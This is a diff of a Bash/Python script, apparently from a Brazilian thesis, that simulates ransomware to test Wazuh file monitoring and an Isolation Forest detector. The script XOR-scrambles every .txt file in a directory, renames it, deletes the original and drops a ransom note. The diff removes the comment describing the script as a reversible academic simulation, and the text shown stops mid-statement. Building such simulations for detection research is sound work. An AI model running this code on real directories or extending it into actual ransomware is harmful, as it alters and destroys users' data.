@@ -1,29 +1,21 @@
 #!/usr/bin/env bash
-# Ransomware-PoC (simulacao academica e reversivel) — TCC II, Semana 8.
-#
-# Reproduz o PADRAO comportamental de um ataque de ransomware (muitas
-# modificacoes de arquivo em sequencia rapida + renomeacao com extensao
-# suspeita + nota de resgate), para validar a deteccao do Wazuh FIM e do
-# Isolation Forest. NAO faz criptografia real: usa um XOR reversivel com
-# chave fixa, apenas para alterar o conteudo/tamanho do arquivo de forma
-# detectavel.
 set -e
 TARGET_DIR="$(cd "${1:-/root/dados_empresa}" && pwd)"
+INTERVALO="${2:-0.5}"
+MAXFILES="${3:-0}"
 CHAVE="LAB"
-
-echo ">> Simulando ataque de ransomware em: $TARGET_DIR"
+echo ">> Simulando ataque de ransomware em: $TARGET_DIR (intervalo=${INTERVALO}s, maxfiles=${MAXFILES})"
 ls -1 "$TARGET_DIR"/*.txt 2>/dev/null || { echo "nenhum .txt encontrado"; exit 0; }
-
-python3 - "$TARGET_DIR" "$CHAVE" <<'PYEOF'
+python3 - "$TARGET_DIR" "$CHAVE" "$INTERVALO" "$MAXFILES" <<'PYEOF'
 import sys, os, time, glob
-
-target_dir, chave = sys.argv[1], sys.argv[2]
+target_dir, chave, intervalo, maxfiles = sys.argv[1], sys.argv[2], float(sys.argv[3]), int(sys.argv[4])
 chave_b = chave.encode()
-
 def xor(data: bytes) -> bytes:
     return bytes(b ^ chave_b[i % len(chave_b)] for i, b in enumerate(data))
-
 arquivos = sorted(glob.glob(os.path.join(target_dir, "*.txt")))
+arquivos = [a for a in arquivos if not a.endswith("LEIA-ME_PARA_RECUPERAR.txt")]
+if maxfiles > 0:
+    arquivos = arquivos[:maxfiles]
 for caminho in arquivos:
     with open(caminho, "rb") as f:
         conteudo = f.read()
@@ -33,8 +25,7 @@ for caminho in arquivos:
         f.write(novo_conteudo)
     os.remove(caminho)
     print(f"   {os.path.basename(caminho)} -> {os.path.basename(novo_caminho)} ({len(novo_conteudo)} bytes)")
-    time.sleep(0.5)
-
+    time.sleep(intervalo)
 nota = os.path.join(target_dir, "LEIA-ME_PARA_RECUPERAR.txt")
 with open(nota, "w") as f:
     f.write(
